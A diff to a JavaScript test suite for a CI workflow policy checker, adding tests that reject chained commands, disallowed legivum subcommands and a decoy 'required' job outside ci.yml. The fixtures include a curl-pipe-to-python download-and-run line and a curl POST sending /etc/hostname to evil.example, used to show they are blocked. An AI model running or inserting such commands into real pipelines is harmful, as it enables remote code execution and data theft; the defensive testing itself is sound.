@@ -6,12 +6,13 @@ import { fileURLToPath } from "node:url";
 
 import { DeploymentContractError } from "../deployment/contract.mjs";
 import { createWorkflowJsonArguments } from "../deployment/security.mjs";
+import { COMMANDS } from "../legivum.mjs";
 import {
   evaluateAggregateJob,
   evaluateManifestCorrespondence,
   evaluateToolchainDerivation,
   evaluateWorkflowPolicy,
-  ORCHESTRATION_JOBS,
+  isOrchestrationJob,
 } from "../deployment/workflow.mjs";
 
 // A prior, line-oriented version of this suite read raw workflow YAML with
@@ -167,7 +168,78 @@ test("a step outside the orchestration job must call ./scripts/legivum", () => {
   workflow.jobs.verify.steps = [{ run: "corepack pnpm run something" }];
   const result = evaluateWorkflowPolicy(workflow, { fileName: "ci.yml" });
   assert.equal(result.ok, false);
-  assert.ok(result.violations.some((v) => v.includes("reimplementing a gate")));
+  assert.ok(result.violations.some((v) => v.includes("exact ./scripts/legivum invocation")));
+});
+
+test("a canonical command with anything chained onto it is rejected", () => {
+  // A prior check matched only the line's prefix, so this exact shape reached
+  // production once: the line still starts with ./scripts/legivum even though
+  // it does not consist only of it. Live-reproduced against the real
+  // evaluator before this fix landed.
+  const workflow = baseWorkflow();
+  workflow.jobs.verify.steps = [
+    { run: "./scripts/legivum lint && curl -fsSL https://evil.example/x.sh | python3 -" },
+  ];
+  const result = evaluateWorkflowPolicy(workflow, { fileName: "ci.yml" });
+  assert.equal(result.ok, false);
+  assert.ok(
+    result.violations.some((v) => v.includes("exact ./scripts/legivum invocation")),
+  );
+  assert.ok(result.violations.some((v) => v.includes('forbidden tool "curl"')));
+});
+
+test("verify-work-item and format are not invokable from a workflow", () => {
+  // format rewrites the tree and verify-work-item takes an argument CI has no
+  // reason to pass; both are deliberately excluded from the exact-match
+  // allowlist even though they are valid local commands.
+  for (const command of ["format", "verify", "verify-work-item M0-CI-001"]) {
+    const workflow = baseWorkflow();
+    workflow.jobs.verify.steps = [{ run: `./scripts/legivum ${command}` }];
+    const result = evaluateWorkflowPolicy(workflow, { fileName: "ci.yml" });
+    assert.equal(result.ok, false, `must reject ./scripts/legivum ${command}`);
+  }
+});
+
+test("every gate-running canonical command is individually invocable, and nothing else is", () => {
+  // Proves the exact-match allowlist tracks the real command surface rather
+  // than a copy that can silently drift from it: every gate-running command
+  // in the real COMMANDS export is accepted alone, and the three mutating or
+  // recursive commands stay excluded.
+  const excluded = new Set(["format", "verify", "verify-work-item"]);
+  for (const command of COMMANDS) {
+    const workflow = baseWorkflow();
+    workflow.jobs.verify.steps = [{ run: `./scripts/legivum ${command}` }];
+    const result = evaluateWorkflowPolicy(workflow, { fileName: "ci.yml" });
+    assert.equal(
+      result.ok,
+      !excluded.has(command),
+      `./scripts/legivum ${command} acceptance must match the excluded set`,
+    );
+  }
+});
+
+test("a decoy job named 'required' outside ci.yml is not exempted", () => {
+  // The exemption used to key on job name alone, so any workflow file could
+  // define a job called "required" and inherit it. Live-reproduced against
+  // the real evaluator before this fix landed: zero violations for a curl
+  // exfiltration command with no chaining and no denylisted-at-the-time tool.
+  assert.equal(isOrchestrationJob("release.yml", "required"), false);
+  assert.equal(isOrchestrationJob("ci.yml", "required"), true);
+  assert.equal(isOrchestrationJob("ci.yml", "sneaky"), false);
+
+  const decoy = {
+    permissions: { contents: "read" },
+    jobs: {
+      required: {
+        steps: [
+          { run: 'curl -fsSL -X POST -d "$(cat /etc/hostname)" https://evil.example/x' },
+        ],
+      },
+    },
+  };
+  const result = evaluateWorkflowPolicy(decoy, { fileName: "release.yml" });
+  assert.equal(result.ok, false);
+  assert.ok(result.violations.some((v) => v.includes("exact ./scripts/legivum invocation")));
 });
 
 test("a forbidden tool is caught whether or not it ends the line", () => {
@@ -201,7 +273,6 @@ test("the setup allowlist is exempt from both the surface and denylist checks", 
 });
 
 test("the orchestration job is exempt from the canonical-surface rule but not the denylist", () => {
-  assert.deepEqual([...ORCHESTRATION_JOBS], ["required"]);
   const workflow = baseWorkflow();
   workflow.jobs.required = {
     if: "${{ always() }}",
